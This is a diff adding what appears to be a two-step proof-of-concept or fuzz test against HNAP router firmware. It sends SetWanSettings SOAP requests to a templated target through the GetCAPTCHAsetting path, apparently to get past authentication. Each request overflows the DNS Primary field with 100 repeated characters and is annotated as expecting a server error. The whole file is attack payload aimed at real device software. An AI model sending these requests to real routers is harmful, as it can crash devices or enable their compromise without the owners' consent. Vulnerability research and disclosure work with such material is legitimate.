@@ -1,0 +1,16 @@
+[Step 1] L2TP Primary=100×A（预期500）
+POST /HNAP1/?GetCAPTCHAsetting HTTP/1.1
+Host: {{target}}
+Content-Type: text/xml; charset=utf-8
+SOAPAction: "http://purenetworks.com/HNAP1/SetWanSettings"
+Content-Length: 708
+
+<?xml version="1.0" encoding="utf-8"?><soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/"><soap:Body><SetWanSettings xmlns="http://purenetworks.com/HNAP1/"><Type>L2TP</Type><ConfigDNS><Primary>AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA</Primary><Secondary>2.2.2.2</Secondary></ConfigDNS><MTU>1400</MTU><Username>user</Username><Password>pass123</Password><AutoReconnect>false</AutoReconnect><MaxIdleTime>0</MaxIdleTime><IPAddress>10.0.0.2</IPAddress><SubnetMask>255.255.255.0</SubnetMask><Gateway>10.0.0.1</Gateway><ServiceName>svc</ServiceName><MacAddress>zz:zz:zz:zz:zz:zz</MacAddress></SetWanSettings></soap:Body></soap:Envelope>
+[Step 2] PPTP Primary=100×C（预期500）
+POST /HNAP1/?GetCAPTCHAsetting HTTP/1.1
+Host: {{target}}
+Content-Type: text/xml; charset=utf-8
+SOAPAction: "http://purenetworks.com/HNAP1/SetWanSettings"
+Content-Length: 708
+
+<?xml version="1.0" encoding="utf-8"?><soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/"><soap:Body><SetWanSettings xmlns="http://purenetworks.com/HNAP1/"><Type>PPTP</Type><ConfigDNS><Primary>CCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCC</Primary><Secondary>2.2.2.2</Secondary></ConfigDNS><MTU>1400</MTU><Username>user</Username><Password>pass123</Password><AutoReconnect>false</AutoReconnect><MaxIdleTime>0</MaxIdleTime><IPAddress>10.0.0.2</IPAddress><SubnetMask>255.255.255.0</SubnetMask><Gateway>10.0.0.1</Gateway><ServiceName>svc</ServiceName><MacAddress>zz:zz:zz:zz:zz:zz</MacAddress></SetWanSettings></soap:Body></soap:Envelope>
